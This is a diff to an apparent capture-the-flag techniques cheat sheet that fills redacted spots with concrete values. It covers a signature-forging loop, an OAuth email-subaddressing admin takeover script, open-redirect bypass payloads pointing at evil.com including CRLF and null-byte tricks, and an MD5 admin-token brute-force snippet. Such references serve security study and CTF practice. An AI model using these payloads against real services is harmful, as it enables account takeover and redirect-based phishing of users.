@@ -274,7 +274,7 @@ for id, sig in known_pairs:
     h = sha256(id.encode())
     for i in range(num_blocks):
         selector = h[i*8] % num_secrets
-        secret = <REDACTED>, sig, i)
+        secret = derive_secret_from_block(h, sig, i)
         secrets[selector] = secret
 
 # Forge for target
@@ -518,7 +518,7 @@ def extract_via_code(host, port):
 
 ## OAuth Email Subaddressing Bypass (HITCON 2017)
 
-**Pattern:** Email subaddressing (`<EMAIL-REDACTED>`) delivers to `<EMAIL-REDACTED>` but is treated as a distinct string. OAuth providers that skip email ownership verification allow registering `<EMAIL-REDACTED>` as a new identity. The relying party normalizes the email (strips `+tag`) and maps it to the existing admin account.
+**Pattern:** Email subaddressing (`user+tag@domain.com`) delivers to `user@domain.com` but is treated as a distinct string. OAuth providers that skip email ownership verification allow registering `admin+anytag@domain.com` as a new identity. The relying party normalizes the email (strips `+tag`) and maps it to the existing admin account.
 
 ```python
 import requests
@@ -529,15 +529,15 @@ import requests
 
 # Step 1: Register with OAuth provider using subaddressed admin email
 oauth_register_payload = {
-    "email": "<EMAIL-REDACTED>",   # delivers to <EMAIL-REDACTED>
+    "email": "admin+attacker@example.com",   # delivers to admin@example.com
     "password": "attacker_password"
 }
 # Register on OAuth provider (if it allows self-registration without verification)
 
 # Step 2: Initiate OAuth flow — get auth code for this "new" identity
-# Step 3: Relying party receives email "<EMAIL-REDACTED>"
-# Step 4: Relying party normalizes: strips "+attacker" → "<EMAIL-REDACTED>"
-# Step 5: Looks up existing account for <EMAIL-REDACTED> → grants attacker admin access
+# Step 3: Relying party receives email "admin+attacker@example.com"
+# Step 4: Relying party normalizes: strips "+attacker" → "admin@example.com"
+# Step 5: Looks up existing account for admin@example.com → grants attacker admin access
 
 r = requests.get("http://target/oauth/callback",
                  params={"code": oauth_code, "state": state})
@@ -550,14 +550,14 @@ r = requests.get("http://target/oauth/callback",
 # 2. Check if OAuth provider allows registration without email verification
 # 3. Check if relying party normalizes emails before account lookup
 
-# Test: register as "<EMAIL-REDACTED>" via OAuth
-# If you're logged into <EMAIL-REDACTED> account → vulnerable
+# Test: register as "yourtestemail+x@gmail.com" via OAuth
+# If you're logged into yourtestemail@gmail.com account → vulnerable
 ```
 
 **Email normalization variations:**
 ```text
 user+tag@domain         → user@domain          (subaddressing, RFC 5321)
-<EMAIL-REDACTED>     → <EMAIL-REDACTED>   (Gmail dot normalization)
+user.name@gmail.com     → username@gmail.com   (Gmail dot normalization)
 USER@DOMAIN             → user@domain          (case folding)
 ```
 
@@ -574,12 +574,12 @@ USER@DOMAIN             → user@domain          (case folding)
 # ?redirect=, ?url=, ?next=, ?return=, ?returnTo=, ?continue=, ?dest=, ?go=
 
 # Bypass techniques for redirect validation:
-https://<EMAIL-REDACTED>          # URL authority confusion
+https://evil.com@target.com          # URL authority confusion
 https://target.com.evil.com          # Subdomain of attacker domain
 //evil.com                           # Protocol-relative URL
 /\evil.com                           # Backslash (nginx normalizes to //evil.com)
 /%0d%0aLocation:%20http://evil.com   # CRLF injection in redirect header
-https://<EMAIL-REDACTED>       # Null byte truncation
+https://target.com%00@evil.com       # Null byte truncation
 https://target.com?@evil.com         # Query string as authority
 /redirect?url=https://evil.com       # Double redirect chain
 ```
@@ -694,7 +694,7 @@ import hashlib, time
 admin_ip = '10.0.0.1'  # observed from server-status
 ts = int(time.time())
 for offset in range(-10, 10):
-    token = <REDACTED>'admin{admin_ip}{ts+offset}'.encode()).hexdigest()
+    token = hashlib.md5(f'admin{admin_ip}{ts+offset}'.encode()).hexdigest()
     print(token)
 "
 ```
